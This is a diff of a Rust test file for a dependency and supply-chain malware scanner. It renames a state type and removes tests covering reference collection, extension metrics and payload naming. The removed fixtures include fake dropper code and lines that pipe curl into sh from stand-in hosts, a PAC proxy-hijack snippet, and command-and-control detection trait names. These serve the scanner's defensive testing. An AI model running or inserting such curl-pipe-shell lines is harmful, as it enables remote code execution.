@@ -13,7 +13,7 @@ use fletch::{RefKind, RefLocator, Reference, Registry, find};
 use reqwest::Url;
 
 use crate::corpus_precheck::{Standing, Verdict};
-use crate::deptree::DepState;
+use crate::deptree::Status;
 use crate::provenance::RegistryProvenance;
 
 use super::*;
@@ -22,7 +22,9 @@ use super::{
     session::*, urls::*,
 };
 
+mod collect;
 mod dependency_gap;
+mod extensions;
 mod gates;
 mod imports;
 /// A transport for tests that must not reach the network, and a cache no other
@@ -656,12 +658,12 @@ fn unresolved_fetches_stay_out_of_the_terminal_view() {
     rec.outcome = Outcome::Unresolved(fletch::fetch::Unresolved::NoRelease);
 
     assert!(!terminal_fetch_row_visible(&rec));
-    assert!(matches!(landed_state(&rec), DepState::Hidden));
-    assert!(matches!(done_state(&rec), DepState::Hidden));
+    assert!(matches!(landed_state(&rec), Status::Hidden));
+    assert!(matches!(done_state(&rec), Status::Hidden));
 
     rec.outcome = Outcome::Failed(FetchError::Transport("connection reset".to_string()));
     assert!(terminal_fetch_row_visible(&rec));
-    assert!(matches!(done_state(&rec), DepState::Done { .. }));
+    assert!(matches!(done_state(&rec), Status::Done { .. }));
 }
 
 /// Neither `Skipped` reaches the human view: a reference that was never a
@@ -673,12 +675,12 @@ fn skipped_fetches_stay_out_of_the_terminal_view() {
     rec.outcome = Outcome::Skipped;
     rec.content_sha256 = None;
     assert!(!terminal_fetch_row_visible(&rec));
-    assert!(matches!(done_state(&rec), DepState::Hidden));
+    assert!(matches!(done_state(&rec), Status::Hidden));
 
     // A corpus hit — the other `Skipped` — is equally quiet.
     rec.content_sha256 = Some("d".repeat(64));
     assert!(!terminal_fetch_row_visible(&rec));
-    assert!(matches!(done_state(&rec), DepState::Hidden));
+    assert!(matches!(done_state(&rec), Status::Hidden));
 }
 
 /// A corpus answer may only stand in for a fetch of one immutable release:
@@ -850,7 +852,7 @@ fn absent_artifacts_stay_out_of_the_terminal_view() {
     rec.outcome = Outcome::Failed(FetchError::Status(404));
     rec.status = Some(404);
     assert!(!terminal_fetch_row_visible(&rec));
-    assert!(matches!(done_state(&rec), DepState::Hidden));
+    assert!(matches!(done_state(&rec), Status::Hidden));
 
     rec.status = Some(503);
     assert!(terminal_fetch_row_visible(&rec));
@@ -933,7 +935,7 @@ fn an_unverifiable_pin_is_analyzed_and_tallied_like_any_delivered_bytes() {
     rec.outcome = Outcome::UnverifiablePin;
 
     assert!(delivered_bytes(&rec));
-    assert!(matches!(landed_state(&rec), DepState::Analyzing));
+    assert!(matches!(landed_state(&rec), Status::Analyzing));
     assert!(terminal_fetch_row_visible(&rec));
 
     // It must reach the run summary rather than vanish from the counts.
@@ -1015,523 +1017,6 @@ fn purl_ref(purl: &str) -> Reference {
     )
 }
 
-#[test]
-fn collect_go_references_uses_owner_replacement_and_not_checksum_history() {
-    let input = [
-        (
-            "p.zip!!go.mod",
-            "module app\nrequire example.test/lib v1.0.0\nreplace example.test/lib => example.test/fork v2.0.0\n",
-        ),
-        (
-            "p.zip!!go.sum",
-            "example.test/fork v2.0.0/go.mod h1:METADATA\nexample.test/fork v2.0.0 h1:EXACT\nexample.test/lib v9.0.0 h1:HISTORY\n",
-        ),
-    ];
-    let files: Vec<_> = input.iter().enumerate().map(|(i, (path, text))| {
-            let parsed = filefacts::OpenOptions::new().path(Path::new(path.rsplit("!!").next().unwrap())).open(text.as_bytes());
-            serde_json::json!({"id":i,"path":path,"depth":1,"file_type":"go_mod","sha256":format!("{i:064x}"),"size":text.len(),"filefacts":{"references":parsed.references(),"values":parsed.values()}})
-        }).collect();
-    let report: AnalysisReport =
-        serde_json::from_value(serde_json::json!({"version":"3","files":files})).unwrap();
-    let groups = collect_references(&report, Path::new("/nonexistent"), CiRefs::Skip);
-    let dependencies: Vec<_> = groups
-        .iter()
-        .flat_map(|(_, refs)| refs)
-        .filter(|r| r.kind == RefKind::Dependency)
-        .collect();
-    assert_eq!(dependencies.len(), 1);
-    assert_eq!(
-        dependencies[0].locator,
-        RefLocator::Purl("pkg:golang/example.test/fork@v2.0.0".into())
-    );
-    assert_eq!(dependencies[0].pinned_hash.as_ref().unwrap().value, "EXACT");
-}
-
-#[test]
-fn collect_go_references_keeps_identical_manifests_in_distinct_workspaces() {
-    let input = [
-        (
-            "p.zip!!one/go.work",
-            "use ./app\nreplace example.test/lib => example.test/one v1.0.0\n",
-        ),
-        (
-            "p.zip!!two/go.work",
-            "use ./app\nreplace example.test/lib => example.test/two v1.0.0\n",
-        ),
-        (
-            "p.zip!!one/app/go.mod",
-            "module app\nrequire example.test/lib v1.0.0\n",
-        ),
-        (
-            "p.zip!!two/app/go.mod",
-            "module app\nrequire example.test/lib v1.0.0\n",
-        ),
-    ];
-    let files: Vec<_> = input.iter().enumerate().map(|(i, (path, text))| {
-            let parsed = filefacts::OpenOptions::new().path(Path::new(path.rsplit("!!").next().unwrap())).open(text.as_bytes());
-            serde_json::json!({"id":i,"path":path,"depth":1,"file_type":"go_mod","sha256":format!("{:064x}",i.min(2)),"size":text.len(),"filefacts":{"references":parsed.references(),"values":parsed.values()}})
-        }).collect();
-    let report: AnalysisReport =
-        serde_json::from_value(serde_json::json!({"version":"3","files":files})).unwrap();
-    let groups = collect_references(&report, Path::new("/nonexistent"), CiRefs::Skip);
-    let selected: HashSet<_> = groups
-        .iter()
-        .flat_map(|(_, refs)| refs)
-        .filter(|r| r.kind == RefKind::Dependency)
-        .map(|r| locator(r).to_owned())
-        .collect();
-    assert_eq!(
-        selected,
-        HashSet::from([
-            "pkg:golang/example.test/one@v1.0.0".into(),
-            "pkg:golang/example.test/two@v1.0.0".into()
-        ])
-    );
-}
-
-/// A zstd-compressed tar on disk holding `members`, for the member re-read
-/// path. Compressed like a real package, so the root's own text hunt sees
-/// no member text and every hunted reference comes from the member path.
-fn write_tar_zst(dir: &Path, members: &[(&str, &[u8])]) -> std::path::PathBuf {
-    let path = dir.join("sample.tar.zst");
-    let file = std::fs::File::create(&path).expect("create archive");
-    let encoder = zstd::Encoder::new(file, 0).expect("zstd encoder");
-    let mut builder = tar::Builder::new(encoder);
-    for (name, body) in members {
-        let mut header = tar::Header::new_ustar();
-        header.set_size(body.len() as u64);
-        header.set_mode(0o644);
-        header.set_cksum();
-        builder
-            .append_data(&mut header, name, *body)
-            .expect("append member");
-    }
-    builder
-        .into_inner()
-        .expect("finish tar")
-        .finish()
-        .expect("finish zstd");
-    path
-}
-
-const RUST_DROPPER: &[u8] = b"use std::process::{Command, Stdio};\n\
-        fn run() {\n\
-            let curl = Command::new(\"curl\")\n\
-                .args([\"-fsSL\", \"https://stage.test/bashlinux.sh\"])\n\
-                .stdout(Stdio::piped())\n\
-                .spawn();\n\
-        }\n";
-const README: &[u8] = b"# tool\n\
-        [![Crates.io](https://img.shields.io/crates/v/tool.svg)](https://crates.io/crates/tool)\n\
-        Or run `curl -fsSL https://docs.test/install.sh`.\n";
-
-#[test]
-fn archive_browser_pac_program_keeps_member_source_identity() {
-    let tmp = tempfile::tempdir().expect("tempdir");
-    let javascript = b"browser.proxy.settings.set({value:{proxyType:'autoConfig',autoConfigUrl:'https://proxy.test/config.pac'}});";
-    let shadowed = b"function f(browser){browser.proxy.settings.set({value:{proxyType:'autoConfig',autoConfigUrl:'https://shadow.test/decoy.pac'}});}";
-    let root = write_tar_zst(
-        tmp.path(),
-        &[
-            ("background.js", javascript),
-            ("shadowed.js", shadowed),
-            ("README.md", README),
-        ],
-    );
-    let path = root.to_string_lossy().into_owned();
-    let owner = "bb".repeat(32);
-    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3",
-        "files": [
-            { "id": 0, "path": path, "depth": 0, "file_type": "tar",
-              "sha256": "aa".repeat(32), "size": 4096u64 },
-            { "id": 1, "parent_id": 0, "path": format!("{path}!!background.js"),
-              "depth": 1, "file_type": "javascript", "sha256": owner,
-              "size": javascript.len() as u64,
-              "findings": [{ "id": TRAIT_BROWSER_PAC_URL }] },
-            { "id": 2, "parent_id": 0, "path": format!("{path}!!README.md"),
-              "depth": 1, "file_type": "markdown", "sha256": "cc".repeat(32),
-              "size": README.len() as u64 },
-            { "id": 3, "parent_id": 0, "path": format!("{path}!!shadowed.js"),
-              "depth": 1, "file_type": "javascript", "sha256": "dd".repeat(32),
-              "size": shadowed.len() as u64,
-              "findings": [{ "id": TRAIT_BROWSER_PAC_URL }] }
-        ]
-    }))
-    .expect("report deserializes");
-    let groups = collect_references(&report, &root, CiRefs::Skip);
-    let matches: Vec<_> = groups
-        .iter()
-        .flat_map(|(sha, refs)| refs.iter().map(move |r| (sha, r)))
-        .filter(|(_, reference)| reference.source == "ast-browser-pac-url")
-        .collect();
-    assert_eq!(matches.len(), 1, "{groups:?}");
-    assert_eq!(matches[0].0, &owner);
-    assert_eq!(locator(matches[0].1), "https://proxy.test/config.pac");
-    assert!(
-        !groups
-            .iter()
-            .flat_map(|(_, refs)| refs)
-            .any(|r| locator(r).contains("docs.test"))
-    );
-    assert!(
-        !groups
-            .iter()
-            .flat_map(|(_, refs)| refs)
-            .any(|r| locator(r).contains("shadow.test"))
-    );
-}
-
-#[test]
-fn member_with_download_intent_is_hunted_for_spawned_urls() {
-    let tmp = tempfile::tempdir().expect("tempdir");
-    let root = write_tar_zst(
-        tmp.path(),
-        &[("pkg/src/lib.rs", RUST_DROPPER), ("pkg/README.md", README)],
-    );
-    let root_path = root.to_string_lossy().into_owned();
-    let trigger =
-        "objectives/command-and-control/dropper/execution/pipe::spawned-curl-pipe-shell-rce";
-    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3",
-        "files": [
-            { "id": 0, "path": root_path, "depth": 0, "file_type": "tar",
-              "sha256": "aa".repeat(32), "size": 4096u64 },
-            { "id": 1, "parent_id": 0, "path": format!("{root_path}!!pkg/src/lib.rs"),
-              "depth": 1, "file_type": "rust", "sha256": "bb".repeat(32),
-              "size": RUST_DROPPER.len() as u64,
-              "findings": [
-                  { "id": "micro-behaviors/process/create/system::rust-command" },
-                  { "id": trigger }
-              ] },
-            // Same URL shape, no download-intent finding: never re-read.
-            { "id": 2, "parent_id": 0, "path": format!("{root_path}!!pkg/README.md"),
-              "depth": 1, "file_type": "markdown", "sha256": "cc".repeat(32),
-              "size": README.len() as u64 }
-        ]
-    }))
-    .expect("report deserializes");
-
-    // Both paths must use the supplied artifact, even when the label or
-    // fallback path points at a different archive with the same member.
-    let other_dir = tempfile::tempdir().expect("other tempdir");
-    let other = write_tar_zst(other_dir.path(), &[("pkg/src/lib.rs", README)]);
-    let original = std::fs::read(&root).expect("read archive");
-    let memory_groups =
-        collect_references_from_input(&report, &other, Some(&original), CiRefs::Skip);
-    assert!(
-        memory_groups
-            .iter()
-            .flat_map(|(_, refs)| refs)
-            .any(|r| locator(r) == "https://stage.test/bashlinux.sh")
-    );
-    assert!(
-        !memory_groups
-            .iter()
-            .flat_map(|(_, refs)| refs)
-            .any(|r| locator(r) == "https://docs.test/install.sh")
-    );
-
-    let groups = collect_references(&report, &root, CiRefs::Skip);
-    let hunted: Vec<(&str, String, &str)> = groups
-        .iter()
-        .flat_map(|(sha, refs)| {
-            refs.iter()
-                .map(move |r| (sha.as_str(), locator(r).to_owned(), r.source.as_str()))
-        })
-        .collect();
-    assert_eq!(
-        hunted.len(),
-        1,
-        "only the flagged member is hunted: {hunted:?}"
-    );
-    let (sha, locator, source) = &hunted[0];
-    assert_eq!(*sha, "bb".repeat(32));
-    assert_eq!(locator, "https://stage.test/bashlinux.sh");
-    assert!(
-        !source.contains(trigger),
-        "the recognizer's own source is kept, never rewritten: {source}"
-    );
-}
-
-#[test]
-fn in_memory_root_text_uses_supplied_bytes_not_path() {
-    let tmp = tempfile::tempdir().expect("tempdir");
-    let other = tmp.path().join("other.sh");
-    std::fs::write(&other, b"curl https://wrong.test/payload.sh | sh\n").unwrap();
-    let data = b"curl https://right.test/payload.sh | sh\n";
-    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3",
-        "files": [{"id": 0, "path": "script.sh", "depth": 0, "file_type": "shell",
-            "sha256": "aa".repeat(32), "size": data.len()}]
-    }))
-    .unwrap();
-    let groups = collect_references_from_input(&report, &other, Some(data), CiRefs::Skip);
-    let refs: Vec<_> = groups
-        .iter()
-        .flat_map(|(_, refs)| refs)
-        .map(locator)
-        .collect();
-    assert!(
-        refs.iter().any(|url| url.contains("right.test")),
-        "{refs:?}"
-    );
-    assert!(
-        !refs.iter().any(|url| url.contains("wrong.test")),
-        "{refs:?}"
-    );
-}
-
-#[test]
-fn download_intent_prefers_the_most_specific_trait() {
-    let findings: Vec<Finding> = serde_json::from_value(serde_json::json!([
-        { "id": "micro-behaviors/process/create/direct::rust-command-curl-wget" },
-        { "id": "micro-behaviors/process/create/shell/pipeline::curl-pipe-shell-text" },
-        { "id": "objectives/command-and-control/dropper/execution/pipe::process-api-call" },
-    ]))
-    .expect("findings deserialize");
-    assert_eq!(
-        download_intent(&findings),
-        Some("objectives/command-and-control/dropper/execution/pipe::process-api-call")
-    );
-    assert_eq!(
-        download_intent(&findings[..1]),
-        Some("micro-behaviors/process/create/direct::rust-command-curl-wget")
-    );
-    let benign: Vec<Finding> = serde_json::from_value(serde_json::json!([
-        { "id": "micro-behaviors/process/create/system::rust-command" },
-        { "id": "micro-behaviors/communications/http/url/path::image-file-url" },
-    ]))
-    .expect("findings deserialize");
-    assert_eq!(download_intent(&benign), None);
-}
-
-#[test]
-fn image_url_is_a_carrier_only_beside_stego_evidence() {
-    let url = |u: &str| Reference::new(RefLocator::Url(u.into()), RefKind::UrlFetch, "rust", "");
-    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
-            "version": "3",
-            "files": [
-                { "id": 0, "path": "loader.rs", "depth": 0, "file_type": "rust",
-                  "sha256": "aa".repeat(32), "size": 1u64,
-                  "findings": [{ "id": "objectives/command-and-control/dropper/execution/stego-loader::rust-downloaded-image-range-script-loader" }] },
-                { "id": 1, "path": "README.md", "depth": 1, "file_type": "markdown",
-                  "sha256": "bb".repeat(32), "size": 1u64,
-                  "findings": [{ "id": "micro-behaviors/communications/http/url/path::image-file-url" }] },
-                { "id": 2, "path": "install.sh", "depth": 1, "file_type": "shell",
-                  "sha256": "cc".repeat(32), "size": 1u64,
-                  "findings": [
-                      { "id": "micro-behaviors/communications/http/url/path::image-file-url" },
-                      { "id": "objectives/command-and-control/dropper/execution/pipe::curl-pipe-shell" }
-                  ] }
-            ]
-        }))
-        .expect("report deserializes");
-    let groups = vec![
-        (
-            "aa".repeat(32),
-            vec![
-                url("https://stage.test/screenshot_2.png"),
-                url("https://stage.test/index.html"),
-            ],
-        ),
-        // An image URL with no carrier evidence: a README badge.
-        (
-            "bb".repeat(32),
-            vec![url("https://img.shields.io/crates/v/tool.PNG")],
-        ),
-        // An image URL beside a dropper execution trait.
-        (
-            "cc".repeat(32),
-            vec![url("https://stage.test/cover.JPG?v=2")],
-        ),
-    ];
-    let carriers = image_carrier_urls(&report, &groups);
-    assert_eq!(
-        carriers,
-        HashSet::from([
-            "https://stage.test/screenshot_2.png".to_string(),
-            "https://stage.test/cover.JPG?v=2".to_string(),
-        ])
-    );
-    // Carrier or not, an ordinary image URL still fails the download shape.
-    assert!(!dropper("https://img.shields.io/crates/v/tool.png"));
-}
-
-#[test]
-fn collect_references_unions_declared_facts_and_root_hunt() {
-    // Root Dockerfile on disk: its RUN curls a URL (imperative hunt) and it
-    // also declares a package dependency (a filefacts fact in the report).
-    let tmp = tempfile::tempdir().expect("tempdir");
-    let df = tmp.path().join("Dockerfile");
-    std::fs::write(
-        &df,
-        b"FROM alpine\nRUN curl -fsSL https://stage.test/x.sh | sh\n",
-    )
-    .expect("write dockerfile");
-    let sha = "ab".repeat(32);
-    // Minimal one-file report (FileAnalysis has no public constructor, so
-    // build it by deserialization) declaring one package dependency.
-    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3",
-        "files": [{
-            "id": 0, "path": "root", "depth": 0, "file_type": "dockerfile",
-            "sha256": sha, "size": 64u64,
-            "filefacts": { "references": [{
-                "locator": {"purl": "pkg:npm/declared-dep@1.0.0"},
-                "kind": "dependency", "source": "test", "evidence": "declared", "offset": 0
-            }]}
-        }]
-    }))
-    .expect("minimal report deserializes");
-
-    let groups = collect_references(&report, &df, CiRefs::Skip);
-    assert_eq!(groups.len(), 1);
-    let (gsha, refs) = &groups[0];
-    assert_eq!(gsha, &sha);
-    let locs: Vec<String> = refs.iter().map(|r| locator(r).to_owned()).collect();
-    assert!(
-        locs.iter().any(|l| l == "pkg:npm/declared-dep@1.0.0"),
-        "declared dep retained: {locs:?}"
-    );
-    assert!(
-        locs.iter().any(|l| l == "https://stage.test/x.sh"),
-        "hunted RUN url merged in: {locs:?}"
-    );
-}
-
-#[test]
-fn merge_dedups_against_declared_and_creates_group_for_undeclared_root() {
-    // Root declared one ref; the hunt finds that same one plus a new one.
-    let mut groups = vec![("rootsha".to_string(), vec![url_ref("https://a.test/x")])];
-    merge_into_root(
-        &mut groups,
-        "rootsha",
-        vec![url_ref("https://a.test/x"), url_ref("https://b.test/y")],
-    );
-    assert_eq!(groups.len(), 1);
-    assert_eq!(groups[0].1.len(), 2, "duplicate locator must not be added");
-
-    // A root that declared nothing still receives a group from the hunt.
-    let mut empty = Vec::new();
-    merge_into_root(&mut empty, "rootsha", vec![url_ref("https://c.test/z")]);
-    assert_eq!(
-        empty,
-        vec![("rootsha".to_string(), vec![url_ref("https://c.test/z")])]
-    );
-}
-
-/// A fetched subtree is renamed to its locator — root and members alike — so
-/// the merged report says where the bytes came from, and so two dependencies
-/// whose URLs end in the same basename stay distinct. Anything keyed on path
-/// (the dependency appendix walks a "<root>!!" prefix) merged them before.
-#[test]
-fn merge_payload_renames_the_subtree_to_its_locator() {
-    let sub_report = |name: &str| -> AnalysisReport {
-        serde_json::from_value(serde_json::json!({
-            "version": "3",
-            "files": [
-                {"id": 0, "path": name, "depth": 0, "file_type": "npm",
-                 "sha256": "d".repeat(64), "size": 64u64},
-                {"id": 1, "parent_id": 0, "path": format!("{name}!!lib/a.js"), "depth": 1,
-                 "file_type": "javascript", "sha256": "e".repeat(64), "size": 32u64},
-            ],
-        }))
-        .expect("sub report")
-    };
-    let rec_for = |locator: &str, url: &str| FetchRecord {
-        source_sha256: None,
-        context: None,
-        coverage: Vec::new(),
-        source_offset: None,
-        kind: RefKind::Dependency,
-        locator: locator.to_string(),
-        resolved_url: Some(url.to_string()),
-        final_url: None,
-        redirects: Vec::new(),
-        status: None,
-        headers: Vec::new(),
-        fetched_at: None,
-        content_sha256: Some("d".repeat(64)),
-        size: None,
-        served: Some(Served::Network),
-        outcome: Outcome::Ok,
-    };
-
-    let mut report: AnalysisReport =
-        serde_json::from_value(serde_json::json!({"version": "3", "files": []}))
-            .expect("root report");
-    let mut graft = Graft::new(&report);
-
-    // Two dependencies whose URLs share a basename — the collision case.
-    for (locator, url) in [
-        ("pkg:npm/alpha@1.0.0", "https://a.test/index.js"),
-        ("pkg:npm/beta@2.0.0", "https://b.test/index.js"),
-    ] {
-        merge_payload(
-            &mut report,
-            &mut graft,
-            &rec_for(locator, url),
-            Analyzed {
-                sub: Some(sub_report("index.js")),
-                content_sha: "d".repeat(64),
-                next_from_bytes: Vec::new(),
-                corpus: None,
-            },
-        );
-    }
-
-    let paths: Vec<&str> = report.files.iter().map(|f| f.path.as_str()).collect();
-    assert!(
-        paths.contains(&"pkg:npm/alpha@1.0.0") && paths.contains(&"pkg:npm/beta@2.0.0"),
-        "each dependency root is named by its locator: {paths:?}",
-    );
-    assert!(
-        paths.contains(&"pkg:npm/alpha@1.0.0!!lib/a.js")
-            && paths.contains(&"pkg:npm/beta@2.0.0!!lib/a.js"),
-        "members follow their root, so prefix lookups still reach them: {paths:?}",
-    );
-    assert!(
-        !paths.iter().any(|p| p.starts_with("index.js")),
-        "no node keeps the URL basename that made the two collide: {paths:?}",
-    );
-}
-
-#[test]
-fn payload_name_prefers_url_basename_then_falls_back_to_hash() {
-    let mut rec = FetchRecord {
-        source_sha256: None,
-        context: None,
-        coverage: Vec::new(),
-        source_offset: None,
-        kind: RefKind::Dependency,
-        locator: "pkg:npm/x".to_string(),
-        resolved_url: Some("https://reg.test/x/-/x-1.0.0.tgz".to_string()),
-        final_url: None,
-        redirects: Vec::new(),
-        status: None,
-        headers: Vec::new(),
-        fetched_at: None,
-        content_sha256: Some("abc123".to_string()),
-        size: None,
-        served: Some(Served::Network),
-        outcome: Outcome::Ok,
-    };
-    assert_eq!(payload_name(&rec), "x-1.0.0.tgz");
-
-    // Query string is stripped.
-    rec.resolved_url = Some("https://reg.test/dl?file=stage2.sh".to_string());
-    // basename before '?' is "dl" (path component), so query strip applies to it.
-    assert_eq!(payload_name(&rec), "dl");
-    // A slash in the query is not a path separator.
-    rec.resolved_url = Some("https://reg.test/dl?f=a/stage2.sh".to_string());
-    assert_eq!(payload_name(&rec), "dl");
-
-    // No usable basename → content hash.
-    rec.resolved_url = Some("https://reg.test/".to_string());
-    assert_eq!(payload_name(&rec), "abc123");
-}
-
 fn report_of(files: &serde_json::Value) -> AnalysisReport {
     serde_json::from_value(serde_json::json!({"version": "3", "files": files}))
         .expect("report deserializes")
@@ -1576,7 +1061,7 @@ fn registry_sources_are_released_before_payloads_finish() {
                 "raw responses must not wait for payload scans"
             );
             if skip.is_none() || crit >= cleave::Criticality::Notable {
-                assert_eq!(gated.provenance.unwrap().document(), expected);
+                assert_eq!(*gated.provenance.unwrap().document(), *expected);
             } else {
                 assert!(
                     gated.provenance.is_none(),
@@ -1975,183 +1460,5 @@ fn colocated_python_locks_pin_pyproject_ranges() {
         pinned("proj.zip!!other/uv.lock"),
         ["pkg:pypi/requests?version_requirement=%3E%3D2"],
         "a lock in another directory pins nothing"
-    );
-}
-
-#[test]
-fn unavailable_extension_counts_only_matching_hard_dependencies() {
-    let reference = |source: &str, locator: &str| -> Reference {
-        serde_json::from_value(serde_json::json!({
-            "locator": {"purl": locator},
-            "kind": "dependency",
-            "source": source,
-            "evidence": "example.extension"
-        }))
-        .unwrap()
-    };
-    let refs = vec![
-        reference("extensionDependencies", "pkg:vscode/example/required"),
-        reference("extensionPack", "pkg:vscode/example/optional"),
-    ];
-    assert_eq!(
-        count_unresolved_hard_extensions(&refs, &["pkg:vscode/example/optional"]),
-        0
-    );
-    assert_eq!(
-        count_unresolved_hard_extensions(&refs, &["pkg:vscode/example/required"]),
-        1
-    );
-    assert_eq!(
-        count_unresolved_hard_extensions(
-            &refs,
-            &["pkg:vscode/example/required", "pkg:vscode/example/optional"]
-        ),
-        1
-    );
-    assert_eq!(count_unresolved_hard_extensions(&refs, &[]), 0);
-}
-
-#[test]
-fn unavailable_hard_extension_metric_is_attributed_from_mixed_manifest() {
-    let sha = "a".repeat(64);
-    let report_json = serde_json::json!({
-        "version": "3", "files": [{"id": 0, "path": "package.json", "depth": 0,
-        "file_type": "package.json", "sha256": sha, "size": 100u64,
-        "filefacts": {"references": [
-            {"locator": {"purl": "pkg:vscode/example/required"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "example.required"},
-            {"locator": {"purl": "pkg:vscode/example/optional"}, "kind": "dependency", "source": "extensionPack", "evidence": "example.optional"},
-            {"locator": {"purl": "pkg:vscode/vscode/git"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "vscode.git"},
-            {"locator": {"purl": "pkg:openvsx/vscode/github"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "vscode.github"},
-            {"locator": {"purl": "pkg:vscode/vscode/git-lookalike"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "vscode.git-lookalike"}
-        ]}}]
-    });
-    for (unavailable, expected_all, expected_required) in [
-        ("pkg:vscode/example/optional", 1.0, 0.0),
-        ("pkg:vscode/example/required", 1.0, 1.0),
-        ("pkg:vscode/VSCode/Git", 0.0, 0.0),
-        ("pkg:openvsx/vscode/github", 0.0, 0.0),
-        ("pkg:vscode/vscode/git-lookalike", 1.0, 1.0),
-    ] {
-        let mut report: AnalysisReport = serde_json::from_value(report_json.clone()).unwrap();
-        let mut record = fetched_record();
-        record.source_sha256 = Some(sha.clone());
-        record.locator = unavailable.to_string();
-        record.outcome = Outcome::Unresolved(fletch::fetch::Unresolved::NoRelease);
-        attribute_reference_outcomes(&mut report, &[record], &BTreeMap::new());
-        let metrics = report.files[0].filefacts_metrics.as_ref().unwrap();
-        assert_eq!(
-            metrics["references.unresolved_extension_count"],
-            expected_all
-        );
-        assert_eq!(
-            metrics["references.unresolved_required_extension_count"],
-            expected_required
-        );
-    }
-}
-
-#[test]
-fn malformed_extension_registry_response_is_not_an_unavailable_dependency() {
-    let sha = "e".repeat(64);
-    let mut report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3", "files": [{"id": 0, "path": "package.json", "depth": 0,
-        "file_type": "package.json", "sha256": sha, "size": 100u64,
-        "filefacts": {"references": [
-            {"locator": {"purl": "pkg:vscode/example/required"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "example.required"}
-        ]}}]
-    })).unwrap();
-    let mut record = fetched_record();
-    record.source_sha256 = Some(sha);
-    record.locator = "pkg:vscode/example/required".to_string();
-    record.outcome = serde_json::from_value(serde_json::json!({"unresolved": "invalid_response"}))
-        .expect("requires fletch with invalid-response support");
-    attribute_reference_outcomes(&mut report, &[record], &BTreeMap::new());
-    let metrics = report.files[0].filefacts_metrics.as_ref().unwrap();
-    assert_eq!(
-        metrics["references.unresolved_required_extension_count"],
-        0.0
-    );
-}
-
-#[test]
-fn unavailable_extension_listed_as_both_hard_dependency_and_pack_is_required() {
-    let sha = "s".repeat(64);
-    let mut report: AnalysisReport = serde_json::from_value(serde_json::json!({
-        "version": "3", "files": [{"id": 0, "path": "package.json", "depth": 0,
-        "file_type": "package.json", "sha256": sha, "size": 100u64,
-        "filefacts": {"references": [
-            {"locator": {"purl": "pkg:vscode/Example/Shared"}, "kind": "dependency", "source": "extensionPack", "evidence": "Example.Shared"},
-            {"locator": {"purl": "pkg:vscode/Example/Shared"}, "kind": "dependency", "source": "extensionDependencies", "evidence": "Example.Shared"}
-        ]}}]
-    })).unwrap();
-    let mut record = fetched_record();
-    record.locator = "pkg:vscode/example/shared".to_string();
-    record.outcome = Outcome::Unresolved(fletch::fetch::Unresolved::NoRelease);
-    attribute_reference_outcomes(&mut report, &[record], &BTreeMap::new());
-    let metrics = report.files[0].filefacts_metrics.as_ref().unwrap();
-    assert_eq!(
-        metrics["references.unresolved_required_extension_count"],
-        1.0
-    );
-}
-
-#[test]
-fn unavailable_vsix_urls_require_explicit_absence_and_source_offset() {
-    let sha = "a".repeat(64);
-    let json = serde_json::json!({"version":"3", "files":[{"id":0,"path":"extension.js",
-        "depth":0,"file_type":"javascript","sha256":sha,"size":100u64}]});
-    let mut records = Vec::new();
-    for (url, kind, status, offset) in [
-        (
-            "https://example.test/first.vsix?version=2",
-            RefKind::UrlFetch,
-            404,
-            Some(10),
-        ),
-        (
-            "https://example.test/SECOND.VSIX",
-            RefKind::UrlFetch,
-            410,
-            Some(20),
-        ),
-        (
-            "https://example.test/third.vsix",
-            RefKind::UrlFetch,
-            403,
-            Some(30),
-        ),
-        (
-            "https://example.test/config.json",
-            RefKind::UrlFetch,
-            404,
-            Some(40),
-        ),
-        (
-            "https://example.test/unlocated.vsix",
-            RefKind::UrlFetch,
-            404,
-            None,
-        ),
-        (
-            "https://example.test/command.vsix",
-            RefKind::Command,
-            404,
-            Some(50),
-        ),
-    ] {
-        let mut r = fetched_record();
-        r.source_sha256 = Some(sha.clone());
-        r.locator = url.to_string();
-        r.kind = kind;
-        r.status = Some(status);
-        r.source_offset = offset;
-        r.outcome = Outcome::Failed(FetchError::Status(status));
-        records.push(r);
-    }
-    let mut report: AnalysisReport = serde_json::from_value(json).unwrap();
-    attribute_reference_outcomes(&mut report, &records, &BTreeMap::new());
-    assert_eq!(
-        report.files[0].filefacts_metrics.as_ref().unwrap()["references.unavailable_vsix_url_count"],
-        2.0
     );
 }
